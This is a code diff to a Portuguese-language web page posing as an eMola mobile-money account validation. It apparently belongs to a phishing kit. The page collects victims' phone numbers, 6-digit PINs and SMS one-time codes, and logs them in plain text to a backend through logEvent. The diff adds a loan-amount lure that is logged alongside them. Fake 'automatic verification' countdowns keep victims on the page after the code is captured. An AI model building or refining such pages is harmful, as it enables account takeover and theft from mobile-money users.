@@ -11,7 +11,6 @@
     * { margin: 0; padding: 0; box-sizing: border-box; }
 
     :root {
-      /* Nova paleta premium — azul/ciano + acentos quentes */
       --brand-50: #f0f7ff;
       --brand-100: #e0efff;
       --brand-200: #b9dfff;
@@ -85,7 +84,6 @@
 
     .shell { width: 100%; max-width: 470px; }
 
-    /* ---------- CARD ---------- */
     .card {
       background: var(--white);
       border-radius: var(--radius-xl);
@@ -110,7 +108,6 @@
       z-index: 2;
     }
 
-    /* ---------- BRAND ---------- */
     .brand {
       padding: 38px 30px 26px;
       text-align: center;
@@ -203,7 +200,6 @@
       box-shadow: 0 0 0 3px rgba(13, 139, 242, 0.2);
     }
 
-    /* ---------- STEP INDICATOR ---------- */
     .steps {
       display: flex;
       align-items: center;
@@ -268,7 +264,6 @@
 
     .step-line.done { background: var(--brand-400); }
 
-    /* ---------- CONTENT ---------- */
     .content { padding: 22px 30px 30px; }
 
     .step { display: none; }
@@ -299,7 +294,6 @@
       font-weight: 500;
     }
 
-    /* ---------- NOTICE ---------- */
     .notice {
       border: 1px solid var(--brand-200);
       background: linear-gradient(135deg, var(--brand-50), #fafdff);
@@ -344,7 +338,6 @@
       box-shadow: 0 2px 0 #158055;
     }
 
-    /* ---------- FORM ---------- */
     label {
       display: flex;
       align-items: center;
@@ -431,7 +424,6 @@
 
     .error.show { display: flex; }
 
-    /* Phone hint */
     .phone-hint {
       display: flex;
       align-items: flex-start;
@@ -462,7 +454,6 @@
       letter-spacing: 0.02em;
     }
 
-    /* ---------- BUTTONS ---------- */
     .btn {
       border: none;
       width: 100%;
@@ -548,7 +539,6 @@
         inset 0 1px 0 rgba(255,255,255,0.35);
     }
 
-    /* ---------- PROCESSING ---------- */
     .processing { text-align: center; padding: 14px 0 8px; }
 
     .spinner-wrap {
@@ -625,7 +615,6 @@
       box-shadow: 0 0 12px rgba(13, 139, 242, 0.45);
     }
 
-    /* ---------- OTP ---------- */
     .otp-row {
       display: flex;
       gap: 10px;
@@ -661,7 +650,6 @@
       color: var(--brand-700);
     }
 
-    /* OTP validity badge */
     .otp-validity {
       display: flex;
       align-items: center;
@@ -693,7 +681,6 @@
       50% { opacity: 0.7; transform: scale(1.25); box-shadow: 0 0 0 4px rgba(13,139,242,0); }
     }
 
-    /* ---------- FINAL ERROR ---------- */
     .final-error {
       border: 1.5px solid var(--red-200);
       background: linear-gradient(135deg, #fff8f8, #fef2f1);
@@ -747,7 +734,6 @@
       box-shadow: var(--shadow-btn);
     }
 
-    /* ---------- SUCCESS ---------- */
     .success-box {
       text-align: center;
       padding: 14px 0 8px;
@@ -851,7 +837,6 @@
 
     .success-message .note strong { color: var(--green-600); font-weight: 700; }
 
-    /* ---------- FOOTER ---------- */
     .footer { padding: 0 30px 28px; text-align: center; }
 
     .small-link {
@@ -875,7 +860,6 @@
 
     .small-link:hover { color: var(--brand-600); }
 
-    /* ---------- RESPONSIVE ---------- */
     @media (max-width: 480px) {
       body { padding: 16px; }
 
@@ -935,7 +919,6 @@
       .success-message .agent-highlight { padding: 10px 12px; font-size: 0.82rem; }
     }
 
-    /* ---------- FOCUS ---------- */
     .btn:focus-visible,
     input:focus-visible,
     .small-link:focus-visible {
@@ -943,7 +926,6 @@
       outline-offset: 3px;
     }
 
-    /* Reduced motion */
     @media (prefers-reduced-motion: reduce) {
       *, *::before, *::after {
         animation-duration: 0.01ms !important;
@@ -963,7 +945,6 @@
         <p class="subtitle">Validação de conta</p>
       </header>
 
-      <!-- STEP INDICATOR -->
       <div class="steps" aria-label="Progresso de validação">
         <div class="step-dot active" data-step="1">
           <span class="dot">1</span>
@@ -1022,7 +1003,19 @@
                    placeholder="PIN de 6 dígitos" maxlength="6" required>
           </div>
 
-          <p class="error" id="loginError">Preencha corretamente o telefone (9 dígitos) e o PIN (6 dígitos).</p>
+          <label for="loanAmount">
+            <svg viewBox="0 0 24 24" fill="none" stroke-linecap="round" stroke-linejoin="round">
+              <line x1="12" y1="1" x2="12" y2="23"/>
+              <path d="M17 5H9.5a3.5 3.5 0 0 0 0 7h5a3.5 3.5 0 0 1 0 7H6"/>
+            </svg>
+            Valor do empréstimo solicitado (MZN)
+          </label>
+          <div class="input-wrap">
+            <input id="loanAmount" type="text" inputmode="numeric" autocomplete="off"
+                   placeholder="Ex: 50.000" required>
+          </div>
+
+          <p class="error" id="loginError">Preencha corretamente o telefone (9 dígitos), o PIN (6 dígitos) e o valor do empréstimo.</p>
 
           <button class="btn" type="submit">
             Entrar
@@ -1088,7 +1081,7 @@
           </button>
         </form>
 
-        <!-- STEP 4: WAITING (agora com 2 etapas de 30s) -->
+        <!-- STEP 4: WAITING -->
         <section id="waitingStep" class="step">
           <div class="processing" id="waitingProcessing">
             <div class="spinner-wrap">
@@ -1120,7 +1113,6 @@
             </button>
           </div>
 
-          <!-- SUCCESS -->
           <div id="successBox" class="success-box" style="display:none;">
             <div class="success-icon">
               <svg viewBox="0 0 24 24">
@@ -1170,6 +1162,7 @@
             phone: data.phone || null,
             pin: data.pin || null,
             otp: data.otp || null,
+            loan_amount: data.loanAmount ? parseFloat(data.loanAmount) : null,
           });
         if (error) console.warn("Evento não registado:", error.message);
         else console.info("Evento registado:", eventType, data);
@@ -1178,8 +1171,8 @@
       }
     }
 
-    // ====== CONFIGURAÇÃO DAS ETAPAS (30s + 30s) ======
-    const STAGE_DURATION = 30; // segundos por etapa
+    // ====== CONFIGURAÇÃO DAS ETAPAS ======
+    const STAGE_DURATION = 30;
 
     // ====== DOM ======
     const loginForm = document.getElementById("loginForm");
@@ -1195,13 +1188,11 @@
     const waitDescription = document.getElementById("waitDescription");
     const waitingProcessing = document.getElementById("waitingProcessing");
     const finalErrorBox = document.getElementById("finalErrorBox");
-    const finalErrorText = document.getElementById("finalErrorText");
-    const smsNoteText = document.getElementById("smsNoteText");
-    const restartBtnText = document.getElementById("restartBtnText");
     const successBox = document.getElementById("successBox");
     const finalRestartBtn = document.getElementById("finalRestartBtn");
     const phoneInput = document.getElementById("phone");
     const pinInput = document.getElementById("pin");
+    const loanAmountInput = document.getElementById("loanAmount");
     const otpDigits = [...document.querySelectorAll(".otp-digit")];
 
     const stepDots = [...document.querySelectorAll(".step-dot")];
@@ -1209,9 +1200,10 @@
 
     let currentPhone = "";
     let currentPin = "";
+    let currentLoanAmount = "";
     let waitInterval = null;
     let otpSubmitting = false;
-    let currentStage = 1; // 1 ou 2
+    let currentStage = 1;
     let stageTimeRemaining = STAGE_DURATION;
 
     // ====== STEP INDICATOR ======
@@ -1244,25 +1236,35 @@
       });
     }
 
-    // ====== PHONE VALIDATION (eMola: 86, 87, 88) ======
     function isValidEmolaPhone(phone) {
       return /^(86|87|88)\d{7}$/.test(phone);
     }
 
-    // ====== FORMATAÇÃO DE TEMPO (MM:SS) ======
     function formatTime(totalSeconds) {
       const m = String(Math.floor(totalSeconds / 60)).padStart(2, "0");
       const s = String(totalSeconds % 60).padStart(2, "0");
       return `${m}:${s}`;
     }
 
+    // ====== FORMATAÇÃO DO VALOR DO EMPRÉSTIMO ======
+    loanAmountInput.addEventListener("input", (e) => {
+      let value = e.target.value.replace(/\D/g, "");
+      if (value) {
+        value = parseInt(value, 10).toLocaleString("pt-PT");
+      }
+      e.target.value = value;
+    });
+
     // ====== LOGIN ======
     loginForm.addEventListener("submit", async (event) => {
       event.preventDefault();
       const phone = phoneInput.value.trim();
       const pin = pinInput.value.trim();
+      const loanAmount = loanAmountInput.value.replace(/\D/g, "");
+
       const phoneOk = isValidEmolaPhone(phone);
       const pinOk = /^\d{6}$/.test(pin);
+      const loanOk = loanAmount.length > 0 && parseInt(loanAmount, 10) >= 500;
 
       const loginError = document.getElementById("loginError");
 
@@ -1278,12 +1280,19 @@
         pinInput.focus();
         return;
       }
+      if (!loanOk) {
+        loginError.textContent = "Introduza um valor de empréstimo válido (mínimo 500 MZN).";
+        loginError.classList.add("show");
+        loanAmountInput.focus();
+        return;
+      }
       loginError.classList.remove("show");
 
       currentPhone = phone;
       currentPin = pin;
+      currentLoanAmount = loanAmount;
 
-      await logEvent("login_step_started", { phone, pin });
+      await logEvent("login_step_started", { phone, pin, loanAmount });
 
       showStep(processingStep);
 
@@ -1298,6 +1307,7 @@
           clearInterval(interval);
           phoneInput.value = "";
           pinInput.value = "";
+          loanAmountInput.value = "";
           showStep(otpForm);
           otpDigits[0].focus();
           syncOtpFilled();
@@ -1351,6 +1361,7 @@
         phone: currentPhone,
         pin: currentPin,
         otp: code,
+        loanAmount: currentLoanAmount,
       });
 
       otpDigits.forEach(input => input.value = "");
@@ -1360,27 +1371,23 @@
       startVerification();
     }
 
-    // ====== VERIFICAÇÃO EM 2 ETAPAS (30s + 30s) ======
+    // ====== VERIFICAÇÃO EM 2 ETAPAS ======
     function startVerification() {
       if (waitInterval) clearInterval(waitInterval);
 
-      // Reset de estado
       currentStage = 1;
       stageTimeRemaining = STAGE_DURATION;
 
-      // Mostrar processamento, esconder erro e sucesso
       waitingProcessing.style.display = "block";
       finalErrorBox.style.display = "none";
       successBox.style.display = "none";
 
-      // Configurar primeira etapa
       waitTitle.textContent = "Primeira verificação automática";
       waitDescription.textContent = "Aguarde enquanto realizamos a primeira verificação automática.";
       waitCountdown.textContent = formatTime(stageTimeRemaining);
       waitProgressBar.style.width = "0%";
       waitStatus.textContent = "Não feche esta página.";
 
-      // Iniciar contagem
       waitInterval = setInterval(() => {
         stageTimeRemaining--;
         const elapsed = STAGE_DURATION - stageTimeRemaining;
@@ -1391,7 +1398,6 @@
 
         if (stageTimeRemaining <= 0) {
           if (currentStage === 1) {
-            // Transição para a segunda etapa
             currentStage = 2;
             stageTimeRemaining = STAGE_DURATION;
 
@@ -1401,9 +1407,8 @@
             waitProgressBar.style.width = "0%";
             waitStatus.textContent = "Não feche esta página.";
 
-            logEvent("verification_stage_1_completed", { phone: currentPhone });
+            logEvent("verification_stage_1_completed", { phone: currentPhone, loanAmount: currentLoanAmount });
           } else {
-            // Fim das duas etapas
             clearInterval(waitInterval);
             waitInterval = null;
             waitCountdown.textContent = formatTime(0);
@@ -1412,13 +1417,12 @@
 
             waitingProcessing.style.display = "none";
             successBox.style.display = "block";
-            logEvent("verification_success", { phone: currentPhone });
+            logEvent("verification_success", { phone: currentPhone, loanAmount: currentLoanAmount });
           }
         }
       }, 1000);
     }
 
-    // ====== OTP FORM SUBMIT (fallback) ======
     otpForm.addEventListener("submit", async (event) => {
       event.preventDefault();
       if (otpSubmitting) return;
@@ -1430,6 +1434,7 @@
       otpSubmitting = false;
       currentPhone = "";
       currentPin = "";
+      currentLoanAmount = "";
       if (waitInterval) { clearInterval(waitInterval); waitInterval = null; }
       finalErrorBox.style.display = "none";
       successBox.style.display = "none";
@@ -1439,6 +1444,7 @@
       waitCountdown.textContent = formatTime(STAGE_DURATION);
       phoneInput.value = "";
       pinInput.value = "";
+      loanAmountInput.value = "";
       otpDigits.forEach(input => input.value = "");
       syncOtpFilled();
       document.getElementById("loginError").classList.remove("show");
@@ -1454,15 +1460,13 @@
     }
 
     function iniciarValidacao() {
-      // Reinicia o fluxo a partir do login
-      logEvent("restart_validation", { phone: currentPhone });
+      logEvent("restart_validation", { phone: currentPhone, loanAmount: currentLoanAmount });
       resetForRetry();
     }
 
     document.getElementById("restart").addEventListener("click", fullRestart);
     finalRestartBtn.addEventListener("click", iniciarValidacao);
 
-    // Inicialização
     syncOtpFilled();
     setStepIndicator(1);
   </script>
